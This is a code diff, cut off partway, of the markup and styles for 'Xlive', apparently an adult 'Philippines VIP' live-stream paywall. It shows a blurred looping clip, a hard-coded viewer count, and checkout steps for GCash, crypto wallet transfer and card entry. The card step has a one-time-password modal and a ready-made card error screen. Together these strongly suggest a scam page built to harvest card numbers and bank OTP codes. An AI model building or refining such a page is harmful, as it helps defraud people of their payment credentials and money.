@@ -3,7 +3,8 @@
 <head>
   <meta charset="UTF-8" />
   <meta name="viewport" content="width=device-width, initial-scale=1.0, maximum-scale=1.0, user-scalable=no" />
-  <title>Xlive — Live Stream</title>
+  <title>Xlive — Philippines VIP Live Stream</title>
+  <meta name="theme-color" content="#e11d48" />
   <style>
     * {
       box-sizing: border-box;
@@ -13,7 +14,7 @@
     }
 
     body {
-      background-color: #09090b;
+      background-color: #06060a;
       color: #ffffff;
       display: flex;
       flex-direction: column;
@@ -23,14 +24,19 @@
       padding: 16px;
     }
 
-    /* Brand Header */
+    .app-shell {
+      width: 100%;
+      max-width: 430px;
+      display: flex;
+      flex-direction: column;
+    }
+
     .header {
       width: 100%;
-      max-width: 440px;
       display: flex;
       align-items: center;
       justify-content: space-between;
-      margin-bottom: 14px;
+      margin-bottom: 12px;
       padding: 0 4px;
     }
 
@@ -44,20 +50,29 @@
     }
 
     .brand span {
-      color: #ef4444;
+      color: #e11d48;
     }
 
-    /* Video Player Container */
+    .region-badge {
+      font-size: 11px;
+      font-weight: 800;
+      color: #fda4af;
+      background: rgba(225, 29, 72, 0.2);
+      padding: 4px 10px;
+      border-radius: 999px;
+    }
+
+    /* Live Video Player Container */
     .player-wrapper {
       position: relative;
       width: 100%;
-      max-width: 440px;
       aspect-ratio: 9 / 16;
-      background-color: #18181b;
+      max-height: 760px;
+      background-color: #121215;
       border-radius: 18px;
       overflow: hidden;
       box-shadow: 0 20px 40px rgba(0, 0, 0, 0.7);
-      border: 1px solid #27272a;
+      border: 1px solid #1f1f27;
     }
 
     video {
@@ -72,7 +87,6 @@
       filter: blur(14px) brightness(0.45);
     }
 
-    /* Top Live Badges */
     .live-overlay-top {
       position: absolute;
       top: 16px;
@@ -92,7 +106,7 @@
     }
 
     .live-pill {
-      background-color: #ef4444;
+      background-color: #e11d48;
       color: #ffffff;
       font-size: 0.75rem;
       font-weight: 700;
@@ -147,6 +161,8 @@
       justify-content: center;
       text-align: center;
       padding: 28px;
+      background: rgba(7, 7, 12, 0.55);
+      backdrop-filter: blur(4px);
       z-index: 20;
       opacity: 0;
       pointer-events: none;
@@ -161,42 +177,42 @@
     .lock-icon {
       width: 52px;
       height: 52px;
-      background: rgba(239, 68, 68, 0.15);
-      border: 1px solid rgba(239, 68, 68, 0.4);
+      background: rgba(225, 29, 72, 0.18);
+      border: 1px solid rgba(225, 29, 72, 0.45);
       border-radius: 50%;
       display: flex;
       align-items: center;
       justify-content: center;
-      margin-bottom: 16px;
-      font-size: 1.4rem;
+      margin-bottom: 14px;
+      font-size: 1.35rem;
     }
 
     .paywall-overlay h2 {
-      font-size: 1.45rem;
+      font-size: 1.4rem;
       font-weight: 800;
-      margin-bottom: 10px;
+      margin-bottom: 8px;
       line-height: 1.25;
     }
 
     .paywall-overlay p {
-      font-size: 0.95rem;
+      font-size: 0.9rem;
       color: #d4d4d8;
-      margin-bottom: 24px;
-      line-height: 1.5;
+      margin-bottom: 22px;
+      line-height: 1.45;
     }
 
     .subscribe-btn {
       width: 100%;
-      max-width: 260px;
-      background: linear-gradient(135deg, #ef4444, #dc2626);
+      max-width: 270px;
+      background: linear-gradient(135deg, #e11d48, #be123c);
       color: #ffffff;
       border: none;
       padding: 15px 24px;
-      font-size: 1rem;
+      font-size: 0.98rem;
       font-weight: 700;
       border-radius: 12px;
       cursor: pointer;
-      box-shadow: 0 8px 20px rgba(239, 68, 68, 0.4);
+      box-shadow: 0 8px 20px rgba(225, 29, 72, 0.38);
       transition: transform 0.15s ease;
     }
 
@@ -204,299 +220,204 @@
       transform: scale(0.97);
     }
 
-    /* Payment Full Page Drawer/Modal */
+    /* Full Subscription Flow Drawer */
     #paymentFullPage {
       display: none;
       position: fixed;
       inset: 0;
-      background: #09090b;
+      background: rgba(0, 0, 0, 0.85);
       z-index: 50;
-      overflow-y: auto;
-      padding: 20px 16px 40px;
-      flex-direction: column;
+      justify-content: center;
+      align-items: center;
     }
 
     #paymentFullPage.active {
       display: flex;
     }
 
-    .payment-shell {
+    .app-container {
+      position: relative;
       width: 100%;
-      max-width: 440px;
-      margin: 0 auto;
+      max-width: 430px;
+      height: 100vh;
+      max-height: 860px;
+      background: #07070c;
+      overflow: hidden;
+      display: flex;
+      flex-direction: column;
+      border: 1px solid #1f1f27;
     }
 
-    .payment-top {
+    .sub-full-header {
       display: flex;
       align-items: center;
       justify-content: space-between;
-      margin-bottom: 20px;
+      padding: 16px 18px;
+      background: #121215;
+      border-bottom: 1px solid #27272a;
+      flex-shrink: 0;
+    }
+
+    .sub-full-body {
+      padding: 16px 18px 28px;
+      flex: 1;
+      overflow-y: auto;
+      display: flex;
+      flex-direction: column;
+    }
+
+    .sub-step {
+      display: none;
+      height: 100%;
+      flex-direction: column;
+    }
+
+    .sub-step.active {
+      display: flex;
     }
 
     .close-btn {
       background: #18181b;
       color: #fff;
       border: 1px solid #27272a;
-      border-radius: 10px;
-      padding: 8px 12px;
-      font-size: 0.85rem;
-      font-weight: 600;
+      border-radius: 9px;
+      padding: 6px 11px;
+      font-size: 12px;
+      font-weight: 700;
       cursor: pointer;
     }
 
-    .sub-step {
-      display: none;
+    .vip-hero-card {
+      background: linear-gradient(135deg, #270e19 0%, #141418 100%);
+      border: 1px solid rgba(225, 29, 72, 0.45);
+      border-radius: 16px;
+      padding: 16px;
+      margin-bottom: 16px;
     }
 
-    .sub-step.active {
-      display: block;
+    .vip-perks-list {
+      list-style: none;
+      margin-top: 10px;
+      display: flex;
+      flex-direction: column;
+      gap: 7px;
+      font-size: 13px;
+      color: #e4e4e7;
+    }
+
+    .subscriber-bar {
+      background: #121215;
+      border: 1px solid #27272a;
+      border-radius: 12px;
+      padding: 12px;
+      margin-bottom: 16px;
+      display: grid;
+      grid-template-columns: 1fr 1fr;
+      gap: 8px;
+    }
+
+    .subscriber-bar input {
+      width: 100%;
+      padding: 9px 11px;
+      border-radius: 9px;
+      border: 1px solid #3f3f46;
+      background: #18181b;
+      color: #fff;
+      font-size: 13px;
+      outline: none;
+    }
+
+    .subscriber-bar input:focus {
+      border-color: #e11d48;
+    }
+
+    .plan-stack {
+      display: flex;
+      flex-direction: column;
+      gap: 10px;
+      margin-bottom: 18px;
     }
 
     .plan-row-card {
-      width: 100%;
-      background: rgba(239, 68, 68, 0.08);
-      border: 1.5px solid #ef4444;
-      border-radius: 14px;
-      padding: 16px;
-      color: #fff;
       display: flex;
       align-items: center;
       justify-content: space-between;
-      text-align: left;
-      margin-bottom: 14px;
-      cursor: pointer;
-    }
-
-    .method-btn {
       width: 100%;
+      padding: 14px 16px;
       background: #18181b;
-      border: 1px solid #27272a;
-      border-radius: 12px;
-      padding: 12px 16px;
+      border: 1.5px solid #3f3f46;
+      border-radius: 14px;
       color: #fff;
-      font-weight: 700;
+      cursor: pointer;
+      text-align: left;
+    }
+
+    .plan-row-card.selected {
+      border-color: #e11d48;
+      background: rgba(225, 29, 72, 0.14);
+    }
+
+    .pay-option {
       display: flex;
       align-items: center;
       justify-content: space-between;
-      margin-top: 10px;
+      width: 100%;
+      padding: 14px 16px;
+      background: #18181b;
+      border: 1px solid #3f3f46;
+      border-radius: 14px;
+      color: #fff;
+      font-size: 15px;
+      font-weight: 700;
       cursor: pointer;
+      margin-bottom: 11px;
     }
 
-    .method-left {
+    .pay-option:hover {
+      border-color: #71717a;
+    }
+
+    .pay-brand-left {
       display: flex;
       align-items: center;
       gap: 12px;
     }
 
-    .gcash-icon-wrap {
-      width: 34px;
-      height: 34px;
-      border-radius: 9px;
-      background: #1972F9;
-      display: inline-flex;
+    .brand-icon-box {
+      width: 40px;
+      height: 40px;
+      border-radius: 11px;
+      display: flex;
       align-items: center;
       justify-content: center;
-      overflow: hidden;
       flex-shrink: 0;
-    }
-
-    .gcash-icon-wrap img {
-      width: 100%;
-      height: 100%;
-      object-fit: cover;
-      display: block;
-    }
-
-    .gcash-hero-badge {
-      width: 64px;
-      height: 64px;
-      border-radius: 16px;
-      background: #1972F9;
-      display: flex;
-      align-items: center;
-      justify-content: center;
       overflow: hidden;
-      margin: 0 auto 12px;
     }
 
-    .gcash-hero-badge img {
+    .btn-primary {
       width: 100%;
-      height: 100%;
-      object-fit: cover;
-      display: block;
-    }
-
-    .crypto-tabs {
-      display: flex;
-      gap: 8px;
-      margin: 14px 0;
-    }
-
-    .crypto-tab {
-      flex: 1;
-      padding: 10px;
-      border-radius: 10px;
-      border: 1px solid #27272a;
-      background: #18181b;
-      color: #a1a1aa;
-      font-weight: 700;
-      cursor: pointer;
-    }
-
-    .crypto-tab.active {
-      border-color: #ef4444;
-      color: #fff;
-      background: rgba(239, 68, 68, 0.14);
-    }
-
-    .card-box {
-      background: #18181b;
-      border: 1px solid #27272a;
-      border-radius: 12px;
-      padding: 10px 12px;
-      margin-bottom: 6px;
-      display: flex;
-      align-items: center;
-      gap: 8px;
-    }
-
-    .card-box.error-border {
-      border-color: #ef4444;
-    }
-
-    .card-box input {
-      width: 100%;
-      background: transparent;
-      border: none;
-      color: #fff;
-      font-size: 0.95rem;
-      outline: none;
-    }
-
-    .field-error {
-      color: #f87171;
-      font-size: 0.78rem;
-      min-height: 18px;
-      margin-bottom: 8px;
-    }
-
-    .primary-action-btn {
-      width: 100%;
-      background: #ef4444;
-      color: #fff;
-      border: none;
-      border-radius: 12px;
       padding: 14px;
-      font-size: 0.95rem;
-      font-weight: 700;
-      cursor: pointer;
-      margin-top: 8px;
-    }
-
-    .secondary-action-btn {
-      width: 100%;
-      background: #27272a;
-      color: #fff;
       border: none;
       border-radius: 12px;
-      padding: 12px;
-      font-size: 0.9rem;
-      font-weight: 600;
-      cursor: pointer;
-      margin-top: 10px;
-    }
-
-    .visa-badge, .amex-badge, .disc-badge, .jcb-badge {
-      font-size: 0.7rem;
-      font-weight: 800;
-      padding: 2px 6px;
-      border-radius: 4px;
-      background: #27272a;
+      background: #e11d48;
       color: #fff;
-    }
-
-    .mc-logo {
-      display: inline-flex;
-      align-items: center;
-    }
-
-    .mc-circle {
-      width: 14px;
-      height: 14px;
-      border-radius: 50%;
-      display: inline-block;
-    }
-
-    .mc-red { background: #ef4444; }
-    .mc-yellow { background: #f59e0b; margin-left: -5px; opacity: 0.9; }
-
-    /* OTP Modal */
-    #otpModal {
-      display: none;
-      position: fixed;
-      inset: 0;
-      background: rgba(0, 0, 0, 0.8);
-      z-index: 80;
-      align-items: center;
-      justify-content: center;
-      padding: 16px;
-    }
-
-    #otpModal.active {
-      display: flex;
-    }
-
-    .otp-card {
-      width: 100%;
-      max-width: 380px;
-      background: #18181b;
-      border: 1px solid #27272a;
-      border-radius: 16px;
-      padding: 22px;
-      text-align: center;
-      position: relative;
-    }
-
-    .otp-boxes {
-      display: flex;
-      gap: 8px;
-      justify-content: center;
-      margin: 16px 0 8px;
-    }
-
-    .otp-digit-box {
-      width: 42px;
-      height: 48px;
-      text-align: center;
-      font-size: 1.2rem;
+      font-size: 14px;
       font-weight: 700;
-      border-radius: 10px;
-      border: 1px solid #3f3f46;
-      background: #09090b;
-      color: #fff;
+      cursor: pointer;
     }
 
-    #cardErrorHeroView {
-      display: none;
-      flex-direction: column;
-      align-items: center;
-      gap: 10px;
-    }
-
-    #cardErrorHeroView.active {
-      display: flex;
-    }
-
-    #cardErrorIcon {
-      width: 48px;
-      height: 48px;
+    .spinner {
+      width: 44px;
+      height: 44px;
+      border: 4px solid #27272a;
+      border-top-color: #3b49b8;
       border-radius: 50%;
-      border: 1px solid #ef4444;
-      display: flex;
-      align-items: center;
-      justify-content: center;
-      font-size: 1.3rem;
-      font-weight: 800;
+      margin: 18px auto 12px;
+      animation: spin 0.9s linear infinite;
+    }
+
+    @keyframes spin {
+      to { transform: rotate(360deg); }
     }
 
     @keyframes pulse {
@@ -504,202 +425,603 @@
       50% { opacity: 0.35; transform: scale(0.85); }
       100% { opacity: 1; transform: scale(1); }
     }
+
+    .crypto-tabs {
+      display: grid;
+      grid-template-columns: repeat(3, 1fr);
+      gap: 8px;
+      margin-bottom: 14px;
+    }
+
+    .crypto-tab {
+      padding: 10px 6px;
+      background: #18181b;
+      border: 1px solid #3f3f46;
+      border-radius: 10px;
+      color: #fff;
+      font-size: 12px;
+      font-weight: 700;
+      cursor: pointer;
+    }
+
+    .crypto-tab.active {
+      border-color: #f59e0b;
+      background: rgba(245, 158, 11, 0.16);
+    }
+
+    .crypto-amount-banner {
+      background: rgba(245, 158, 11, 0.14);
+      border: 1px solid rgba(251, 191, 36, 0.45);
+      border-radius: 12px;
+      padding: 11px 14px;
+      margin-bottom: 12px;
+      text-align: center;
+    }
+
+    .crypto-fiat-line {
+      font-size: 16px;
+      font-weight: 800;
+      color: #ffffff;
+    }
+
+    .crypto-coin-line {
+      font-size: 15px;
+      font-weight: 800;
+      color: #fbbf24;
+      margin-top: 2px;
+    }
+
+    .qr-img {
+      width: 175px;
+      height: 175px;
+      border-radius: 12px;
+      background: #fff;
+      padding: 8px;
+      margin: 12px auto;
+      display: block;
+    }
+
+    .addr-box {
+      background: #09090b;
+      border: 1px solid #3f3f46;
+      border-radius: 10px;
+      padding: 11px;
+      font-size: 12px;
+      word-break: break-all;
+      margin: 10px 0 12px;
+    }
+
+    .card-field-group {
+      margin-bottom: 8px;
+    }
+
+    .card-ui-label {
+      display: block;
+      font-size: 11px;
+      color: #d4d4d8;
+      margin-bottom: 4px;
+      font-weight: 600;
+    }
+
+    .card-ui-input-box {
+      display: flex;
+      align-items: center;
+      justify-content: space-between;
+      border: 1px solid #3f3f46;
+      border-radius: 9px;
+      padding: 10px 12px;
+      background: #18181b;
+      gap: 8px;
+    }
+
+    .card-ui-input-box.error-border {
+      border-color: #ef4444;
+    }
+
+    .card-ui-input-box:focus-within {
+      border-color: #14b8a6;
+    }
+
+    .card-ui-input-box.error-border:focus-within {
+      border-color: #ef4444;
+    }
+
+    .card-ui-input-box input {
+      border: none;
+      outline: none;
+      width: 100%;
+      font-size: 14px;
+      font-weight: 600;
+      color: #ffffff;
+      background: transparent;
+    }
+
+    .card-field-error {
+      color: #f87171;
+      font-size: 11px;
+      font-weight: 600;
+      margin-top: 3px;
+      min-height: 14px;
+      line-height: 1.25;
+    }
+
+    .card-ui-row {
+      display: grid;
+      grid-template-columns: 1fr 1fr;
+      gap: 10px;
+    }
+
+    .card-brand-slot {
+      display: inline-flex;
+      align-items: center;
+      justify-content: center;
+      min-width: 34px;
+      height: 22px;
+      flex-shrink: 0;
+    }
+
+    .visa-badge {
+      background: #1a1f71;
+      color: #ffffff;
+      font-size: 11px;
+      font-weight: 900;
+      font-style: italic;
+      letter-spacing: 0.5px;
+      padding: 3px 6px;
+      border-radius: 4px;
+    }
+
+    .mc-logo {
+      display: flex;
+      align-items: center;
+      flex-shrink: 0;
+    }
+
+    .mc-circle {
+      width: 15px;
+      height: 15px;
+      border-radius: 50%;
+    }
+
+    .mc-red { background: #eb001b; }
+    .mc-yellow { background: #f79e1b; margin-left: -6px; opacity: 0.92; }
+
+    .amex-badge {
+      background: #2e77bc;
+      color: #ffffff;
+      font-size: 9px;
+      font-weight: 800;
+      padding: 3px 5px;
+      border-radius: 4px;
+    }
+
+    .disc-badge {
+      background: #ff6000;
+      color: #ffffff;
+      font-size: 9px;
+      font-weight: 800;
+      padding: 3px 5px;
+      border-radius: 4px;
+    }
+
+    .jcb-badge {
+      background: #0e4c96;
+      color: #ffffff;
+      font-size: 9px;
+      font-weight: 800;
+      padding: 3px 5px;
+      border-radius: 4px;
+    }
+
+    .card-info-circle {
+      color: #14b8a6;
+      border: 1.5px solid #14b8a6;
+      border-radius: 50%;
+      width: 17px;
+      height: 17px;
+      display: inline-flex;
+      align-items: center;
+      justify-content: center;
+      font-size: 10px;
+      font-weight: 700;
+      flex-shrink: 0;
+    }
+
+    .card-submit-btn {
+      width: 100%;
+      background: #3b49b8;
+      color: #ffffff;
+      border: none;
+      border-radius: 12px;
+      padding: 14px;
+      font-size: 14px;
+      font-weight: 700;
+      cursor: pointer;
+      margin-top: 4px;
+    }
+
+    .otp-popup-overlay {
+      position: absolute;
+      inset: 0;
+      z-index: 90;
+      background: rgba(0, 0, 0, 0.84);
+      display: none;
+      align-items: center;
+      justify-content: center;
+      padding: 20px;
+    }
+
+    .otp-popup-overlay.active {
+      display: flex;
+    }
+
+    .otp-popup-box {
+      background: #18181b;
+      border: 1px solid #3f3f46;
+      width: 100%;
+      max-width: 350px;
+      border-radius: 18px;
+      padding: 24px 18px;
+      text-align: center;
+    }
+
+    .otp-boxes-row {
+      display: flex;
+      justify-content: space-between;
+      gap: 6px;
+      margin: 18px 0 20px;
+    }
+
+    .otp-digit-box {
+      width: 42px;
+      height: 48px;
+      border: 1.5px solid #3f3f46;
+      border-radius: 8px;
+      background: #09090b;
+      color: #ffffff;
+      text-align: center;
+      font-size: 18px;
+      font-weight: 700;
+      outline: none;
+    }
+
+    .otp-digit-box:focus {
+      border-color: #3b49b8;
+    }
+
+    .card-error-hero {
+      display: none;
+      flex-direction: column;
+      align-items: center;
+      text-align: center;
+      padding: 10px 6px 4px;
+    }
+
+    .card-error-hero.active {
+      display: flex;
+    }
+
+    .card-error-icon-circle {
+      width: 64px;
+      height: 64px;
+      border-radius: 50%;
+      background: rgba(239, 68, 68, 0.16);
+      border: 2px solid #ef4444;
+      color: #f87171;
+      display: flex;
+      align-items: center;
+      justify-content: center;
+      font-size: 32px;
+      font-weight: 900;
+      margin-bottom: 14px;
+    }
+
+    .card-error-title {
+      font-size: 20px;
+      font-weight: 800;
+      color: #ffffff;
+      margin-bottom: 8px;
+    }
+
+    .card-error-desc {
+      font-size: 13px;
+      color: #d4d4d8;
+      line-height: 1.45;
+      margin-bottom: 18px;
+    }
+
+    .close-link {
+      display: inline-block;
+      margin-top: 10px;
+      font-size: 12px;
+      color: #a1a1aa;
+      background: none;
+      border: none;
+      cursor: pointer;
+    }
+
+    .vip-active-banner {
+      display: none;
+      background: rgba(34, 197, 94, 0.14);
+      border: 1px solid rgba(34, 197, 94, 0.45);
+      border-radius: 12px;
+      padding: 12px 14px;
+      margin-bottom: 14px;
+      color: #bbf7d0;
+      font-size: 13px;
+    }
   </style>
 </head>
 <body>
-
-  <div class="header">
-    <div class="brand"><span>X</span>live</div>
-  </div>
-
-  <div class="player-wrapper">
-    <div class="live-overlay-top">
-      <div class="live-badges">
-        <div class="live-pill"><span class="live-dot"></span> LIVE</div>
-        <div class="viewer-pill" id="viewerCount">1,428 watching</div>
-      </div>
+  <div class="app-shell">
+    <div class="header">
+      <div class="brand"><span>X</span>live</div>
+      <span class="region-badge">🇵🇭 VIP · PHP</span>
     </div>
 
-    <video id="liveVideo" autoplay muted playsinline>
-      <source src="clip.mp4" type="video/mp4" />
-      Your browser does not support the video tag.
-    </video>
+    <div class="player-wrapper">
+      <div class="live-overlay-top">
+        <div class="live-badges">
+          <div class="live-pill"><span class="live-dot"></span> LIVE</div>
+          <div class="viewer-pill" id="viewerCount">1,428 watching</div>
+        </div>
+      </div>
 
-    <button class="unmute-btn" id="unmuteBtn" type="button" onclick="toggleSound()">Tap for Sound</button>
+      <video id="liveVideo" autoplay muted playsinline>
+        <source src="clip.mp4" type="video/mp4" />
+        Your browser does not support the video tag.
+      </video>
 
-    <div class="paywall-overlay" id="paywallOverlay">
-      <div class="lock-icon">🔒</div>
-      <h2>Continue Watching Live</h2>
-      <p>Subscribe now for ₱99 to unlock the full live stream.</p>
-      <button class="subscribe-btn" id="openSubscribeBtn" type="button">
-        Subscribe — ₱99
-      </button>
+      <button class="unmute-btn" id="unmuteBtn" type="button" onclick="toggleSound()">Tap for Sound</button>
+
+      <div class="paywall-overlay" id="paywallOverlay">
+        <div class="lock-icon">🔒</div>
+        <h2>Continue Watching Live</h2>
+        <p>Upgrade to Philippines VIP starting at ₱580 to unlock full HD streams and exclusive access.</p>
+        <button class="subscribe-btn" id="openSubscribeBtn" type="button">
+          Unlock VIP Access
+        </button>
+      </div>
     </div>
   </div>
 
   <!-- Full Subscription & Checkout Flow -->
   <div id="paymentFullPage">
-    <div class="payment-shell">
-      <div class="payment-top">
-        <div style="font-weight:800; font-size:1.1rem;">
-          Subscription (<span id="activeCurrencyCodeLabel">PHP</span>)
-        </div>
-        <button type="button" class="close-btn" id="closeModalBtn">Close</button>
-      </div>
+    <div class="app-container">
 
-      <!-- Step 1: Single ₱99 Plan & Payment Method -->
-      <div id="stepSelectPlan" class="sub-step active">
-        <div id="planStackContainer"></div>
-
-        <button type="button" class="method-btn" id="gcashPayOptionBtn" onclick="openGCashFlow()">
-          <span class="method-left">
-            <span class="gcash-icon-wrap">
-              <img
-                src="gcash-icon.png"
-                alt="GCash icon"
-                onerror="this.onerror=null; this.src='https://thumb.wikimedia.org/wikipedia/commons/thumb/5/52/GCash_logo.svg/3840px-GCash_logo.svg.png?utm_source=commons.wikimedia.org&utm_campaign=index&utm_content=thumbnail';"
-              />
-            </span>
-            <span>Pay with GCash</span>
-          </span>
-          <span>→</span>
-        </button>
-
-        <button type="button" class="method-btn" onclick="openCryptoFlow()">
-          <span>Pay with Crypto (BTC / USDT)</span>
-          <span>→</span>
-        </button>
-
-        <button type="button" class="method-btn" onclick="openCardFlow()">
-          <span>Pay with Card</span>
-          <span>→</span>
-        </button>
-      </div>
-
-      <!-- Step 2: GCash -->
-      <div id="stepGCash" class="sub-step">
-        <div style="text-align:center; margin-bottom:14px;">
-          <div class="gcash-hero-badge">
-            <img
-              src="gcash-icon.png"
-              alt="GCash icon"
-              onerror="this.onerror=null; this.src='https://thumb.wikimedia.org/wikipedia/commons/thumb/5/52/GCash_logo.svg/3840px-GCash_logo.svg.png?utm_source=commons.wikimedia.org&utm_campaign=index&utm_content=thumbnail';"
-            />
+      <!-- STEP 1: PLAN & PAYMENT METHOD SELECTION (PHILIPPINES PHP) -->
+      <div class="sub-step active" id="stepSelectPlan">
+        <div class="sub-full-header">
+          <span style="font-size:17px; font-weight:800;">🇵🇭 Philippines VIP</span>
+          <div style="display:flex; align-items:center; gap:8px;">
+            <span style="font-size:11px; font-weight:800; color:#fda4af; background:rgba(225,29,72,0.2); padding:4px 9px; border-radius:999px;">PHP</span>
+            <button type="button" class="close-btn" id="closeModalBtn">Close</button>
           </div>
-          <h3 style="margin-bottom:6px;">GCash Checkout</h3>
-          <p id="gcashPlanSummary" style="color:#38bdf8; font-weight:700; font-size:0.95rem;"></p>
         </div>
 
-        <div id="gcashWaitingState" style="text-align:center;">
-          <p style="font-size:0.9rem; color:#d4d4d8;">Waiting for payment link approval...</p>
-        </div>
-
-        <div id="gcashReadyState" style="display:none;">
-          <a id="gcashPaymentLinkBtn" href="#" target="_blank" rel="noopener noreferrer" class="primary-action-btn" style="display:block; text-align:center; text-decoration:none; background:#1972F9;">
-            Open GCash Payment Link
-          </a>
-        </div>
-
-        <button type="button" class="secondary-action-btn" onclick="showStep('stepSelectPlan')">Back</button>
-      </div>
-
-      <!-- Step 3: Crypto -->
-      <div id="stepCrypto" class="sub-step">
-        <h3 style="margin-bottom:6px;">Crypto Checkout</h3>
-        <p id="cryptoFiatAmountText" style="font-weight:700;"></p>
-        <p id="cryptoCoinAmountText" style="color:#f43f5e; font-size:0.9rem; margin-top:4px;"></p>
-
-        <div class="crypto-tabs">
-          <button type="button" class="crypto-tab active" onclick="switchCrypto('btc', this)">BTC</button>
-          <button type="button" class="crypto-tab" onclick="switchCrypto('trx', this)">TRC20</button>
-          <button type="button" class="crypto-tab" onclick="switchCrypto('bsc', this)">BEP20</button>
-        </div>
-
-        <p id="cryptoNetLabel" style="font-size:0.85rem; color:#a1a1aa; margin-bottom:8px;"></p>
-        <div style="background:#18181b; border:1px solid #27272a; border-radius:10px; padding:10px; word-break:break-all; font-size:0.85rem;" id="cryptoAddrText"></div>
-        <button type="button" class="secondary-action-btn" id="copyAddrBtn" onclick="copyCryptoAddr()">Copy Wallet Address</button>
-
-        <div style="margin-top:14px; text-align:center;">
-          <img id="cryptoQrImg" alt="Wallet QR Code" style="width:160px; height:160px; border-radius:10px; background:#fff; padding:6px;" />
-        </div>
-
-        <button type="button" class="secondary-action-btn" onclick="showStep('stepSelectPlan')">Back</button>
-      </div>
-
-      <!-- Step 4: Card -->
-      <div id="stepCard" class="sub-step">
-        <h3 style="margin-bottom:6px;">Card Checkout</h3>
-        <p id="cardPlanSummary" style="color:#a1a1aa; font-size:0.85rem; margin-bottom:14px;"></p>
-
-        <form id="cardForm" novalidate>
-          <div class="card-box" id="cardHolderBox">
-            <input type="text" id="cardHolderInput" placeholder="Cardholder Name" autocomplete="cc-name" />
+        <div class="sub-full-body">
+          <div class="vip-active-banner" id="vipActiveBanner">
+            <strong>VIP Subscription Active</strong> — Your Philippines VIP access is unlocked.
           </div>
-          <div class="field-error" id="cardHolderError"></div>
 
-          <div class="card-box" id="cardNumberBox">
-            <input type="text" id="cardNumberInput" inputmode="numeric" placeholder="Card Number" autocomplete="cc-number" />
-            <span id="cardBrandBadge"></span>
+          <div class="vip-hero-card">
+            <div style="font-size:15px; font-weight:800; color:#fff;">VIP All-Access Pass (Philippines)</div>
+            <ul class="vip-perks-list">
+              <li>✓ Unlimited Full HD Live Streams without interruptions</li>
+              <li>✓ Unlock 4,850+ exclusive full-length videos</li>
+              <li>✓ Direct private messaging with accounts</li>
+            </ul>
           </div>
-          <div class="field-error" id="cardNumberError"></div>
 
-          <div style="display:flex; gap:10px;">
-            <div style="flex:1;">
-              <div class="card-box" id="cardExpiryBox">
-                <input type="text" id="cardExpiryInput" inputmode="numeric" placeholder="MM/YY" autocomplete="cc-exp" />
+          <div style="font-size:12px; font-weight:700; color:#a1a1aa; margin-bottom:6px;">SUBSCRIBER DETAILS</div>
+          <div class="subscriber-bar">
+            <input id="subNameInput" type="text" placeholder="Your name (optional)" />
+            <input id="subPhoneInput" type="tel" placeholder="+63 917 123 4567" />
+          </div>
+
+          <div style="font-size:13px; font-weight:700; color:#a1a1aa; margin-bottom:8px;">SELECT PLAN (PHP)</div>
+          <div class="plan-stack" id="planStackContainer"></div>
+
+          <div style="font-size:13px; font-weight:700; color:#a1a1aa; margin-bottom:8px;">SELECT PAYMENT METHOD</div>
+
+          <button type="button" class="pay-option" id="gcashPayOptionBtn" onclick="openGCashFlow()">
+            <div class="pay-brand-left">
+              <div class="brand-icon-box" style="background:#1972F9;">
+                <img src="./gcash.png" alt="GCash" style="width:100%; height:100%; object-fit:cover; display:block;" onerror="this.style.display='none'; this.nextElementSibling.style.display='flex';" />
+                <span style="display:none; width:100%; height:100%; align-items:center; justify-content:center; color:#fff; font-weight:900; font-size:20px;">G</span>
               </div>
-              <div class="field-error" id="cardExpiryError"></div>
+              <div style="text-align:left;">
+                <div>GCash</div>
+                <div style="font-size:11px; color:#a1a1aa; font-weight:500;">Instant e-wallet checkout</div>
+              </div>
+            </div>
+            <span style="color:#a1a1aa;">›</span>
+          </button>
+
+          <button type="button" class="pay-option" onclick="openCryptoFlow()">
+            <div class="pay-brand-left">
+              <div class="brand-icon-box" style="background:#f59e0b;">
+                <svg width="24" height="24" viewBox="0 0 32 32" fill="none">
+                  <path d="M13 8V24M18 8V24M10.5 11H19C20.7 11 22 12.1 22 13.6C22 14.9 21 15.8 19.6 16C21.3 16.2 22.5 17.3 22.5 18.8C22.5 20.5 21.1 21.6 19.2 21.6H10.5" stroke="#09090b" stroke-width="2.6" stroke-linecap="round" stroke-linejoin="round"/>
+                </svg>
+              </div>
+              <div style="text-align:left;">
+                <div>Cryptocurrency</div>
+                <div style="font-size:11px; color:#a1a1aa; font-weight:500;">BTC · USDT (TRC20 / BEP20)</div>
+              </div>
+            </div>
+            <span style="color:#a1a1aa;">›</span>
+          </button>
+
+          <button type="button" class="pay-option" onclick="openCardFlow()">
+            <div class="pay-brand-left">
+              <div class="brand-icon-box" style="background:#2563eb;">
+                <svg width="24" height="24" viewBox="0 0 32 32" fill="none">
+                  <rect x="4" y="8" width="24" height="16" rx="3" stroke="#ffffff" stroke-width="2.3"/>
+                  <path d="M4 13.5H28" stroke="#ffffff" stroke-width="2.3"/>
+                  <rect x="8" y="17.5" width="5" height="3" rx="0.8" fill="#ffffff"/>
+                </svg>
+              </div>
+              <div style="text-align:left;">
+                <div>Credit / Debit Card</div>
+                <div style="font-size:11px; color:#a1a1aa; font-weight:500;">Visa · Mastercard · OTP Verified</div>
+              </div>
+            </div>
+            <span style="color:#a1a1aa;">›</span>
+          </button>
+        </div>
+      </div>
+
+      <!-- STEP 2: GCASH EXPRESS PAY -->
+      <div class="sub-step" id="stepGCash">
+        <div class="sub-full-header">
+          <button type="button" onclick="showStep('stepSelectPlan')" style="background:none; border:none; color:#fff; font-size:14px; font-weight:700; cursor:pointer;">← Change Method</button>
+          <span style="font-size:15px; font-weight:800; color:#38bdf8;">GCash Checkout</span>
+          <span style="width:40px;"></span>
+        </div>
+
+        <div class="sub-full-body" style="justify-content:center; align-items:center; text-align:center;">
+          <div style="width:68px; height:68px; border-radius:18px; background:#1972F9; display:flex; align-items:center; justify-content:center; margin-bottom:14px; overflow:hidden;">
+            <img src="./gcash.png" alt="GCash" style="width:100%; height:100%; object-fit:cover; display:block;" onerror="this.style.display='none'; this.nextElementSibling.style.display='flex';" />
+            <span style="display:none; width:100%; height:100%; align-items:center; justify-content:center; color:#fff; font-weight:900; font-size:32px;">G</span>
+          </div>
+          <div style="font-size:20px; font-weight:800; margin-bottom:4px;">GCash Express Pay</div>
+          <div id="gcashPlanSummary" style="font-weight:700; font-size:15px; color:#38bdf8; margin-bottom:16px;">1 Month — ₱580</div>
+
+          <div id="gcashWaitingState" style="background:#121215; border:1px solid #27272a; border-radius:16px; padding:22px; width:100%;">
+            <div class="spinner"></div>
+            <div style="font-weight:700; font-size:14px; margin-bottom:6px;">Connecting to GCash. PLEASE WAIT...</div>
